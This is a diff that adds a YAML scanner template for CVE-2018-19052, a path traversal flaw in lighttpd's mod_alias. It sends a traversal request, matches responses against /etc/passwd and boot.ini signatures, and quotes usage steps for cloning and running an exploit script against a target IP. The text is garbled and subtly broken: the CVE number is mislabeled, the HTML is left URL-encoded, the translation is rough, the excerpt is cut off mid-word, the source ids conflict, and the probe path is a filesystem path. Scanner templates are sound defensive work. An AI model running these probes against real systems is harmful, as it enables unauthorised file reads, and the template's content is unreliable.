@@ -1,0 +1,136 @@
+Id:
+VulnIde: 'vuln-Tss-5469'
+Name: 'cve-2018-19052- 目录遍历漏洞'
+CVEId: 'cve-2018-19052'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/srv/www/hosts/HOSTNAME/images../'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cve-2018-19052- 目录遍历漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3Ecve-2022-19052%3C/h1%3E
+  %3Cp%3E'[mo_alias]'安全性：具有特定别名的潜在路径穿越%3Cbr%3E
+  安全性：别名上方单个目录的潜在路径穿越%3Cbr%3E
+  目标具有特定mo_alias配置，其中匹配的别名%3Cbr%3E
+  不以“/”结尾，但别名目标文件系统路径确实以“/”结尾。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ee.g. server.docroot = "/srv/www/host/HOSTNAME/docroot"
+   alias.url = ( "/img" => "/srv/www/hosts/HOSTNAME/images/" )
+  %3C/pre%3E
+  %3Cp%3E如果恶意URL“/IMG./“如果通过，请求就会是%3Cbr%3E
+  对于目录“/srv/www/hosts/HOSTName/images/../“这将解决%3Cbr%3E
+  发送至“/srv/www/hosts/HOSTName/”。 如果启用了mo_dirlisting，则%3Cbr%3E
+  不是默认值，这将导致列出%3Cbr%3E
+  别名上方的目录。 攻击者也可能试图直接%3Cbr%3E
+  访问该路径下的任何位置的文件，该路径比%3Cbr%3E
+  预期的别名路径。%3C/p%3E
+  %3Cp%3E##UTE信用：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EOrange Tsai(@orange_8361) from DEVCORE
+  Script by 1vere$k
+  %3C/pre%3E
+  %3Cp%3E##用途%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E1. git clone https://github.com/iveresk/cve-2018-19052.git
+  2. cd cve-2018-19052
+  3. chmod +x cve-2018-19052.sh
+  4. ./cve-2018-19052.sh -t <IP> or ./cve-2018-19052.sh -f <File_Name>
+  %3C/pre%3E
+  %3Cp%3E##联系%3Cbr%3E
+  您可以通过[Keybase]（https://keybase.io/1veresk）与我联系以获取任何详细信息。%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # cve-2022-19052
+  `[mod_alias]` security: potential path traversal with specific configs  
+  Security: pote
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-9355）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109355
+  https://github.com/iveresk/cve-2018-19052
+  https://github.com/iveresk/cve-2018-19052.git
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cve-2018-19052- 目录遍历漏洞
+    Description: |
+      【语料描述】cve-2018-19052- 目录遍历漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3Ecve-2022-19052%3C/h1%3E
+      %3Cp%3E'[mo_alias]'安全性：具有特定别名的潜在路径穿越%3Cbr%3E
+      安全性：别名上方单个目录的潜在路径穿越%3Cbr%3E
+      目标具有特定mo_alias配置，其中匹配的别名%3Cbr%3E
+      不以“/”结尾，但别名目标文件系统路径确实以“/”结尾。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ee.g. server.docroot = "/srv/www/host/HOSTNAME/docroot"
+       alias.url = ( "/img" => "/srv/www/hosts/HOSTNAME/images/" )
+      %3C/pre%3E
+      %3Cp%3E如果恶意URL“/IMG./“如果通过，请求就会是%3Cbr%3E
+      对于目录“/srv/www/hosts/HOSTName/images/../“这将解决%3Cbr%3E
+      发送至“/srv/www/hosts/HOSTName/”。 如果启用了mo_dirlisting，则%3Cbr%3E
+      不是默认值，这将导致列出%3Cbr%3E
+      别名上方的目录。 攻击者也可能试图直接%3Cbr%3E
+      访问该路径下的任何位置的文件，该路径比%3Cbr%3E
+      预期的别名路径。%3C/p%3E
+      %3Cp%3E##UTE信用：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EOrange Tsai(@orange_8361) from DEVCORE
+      Script by 1vere$k
+      %3C/pre%3E
+      %3Cp%3E##用途%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E1. git clone https://github.com/iveresk/cve-2018-19052.git
+      2. cd cve-2018-19052
+      3. chmod +x cve-2018-19052.sh
+      4. ./cve-2018-19052.sh -t <IP> or ./cve-2018-19052.sh -f <File_Name>
+      %3C/pre%3E
+      %3Cp%3E##联系%3Cbr%3E
+      您可以通过[Keybase]（https://keybase.io/1veresk）与我联系以获取任何详细信息。%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # cve-2022-19052
+      `[mod_alias]` security: potential path traversal with specific configs  
+      Security: pote
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-9355）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-9355)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-9355). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
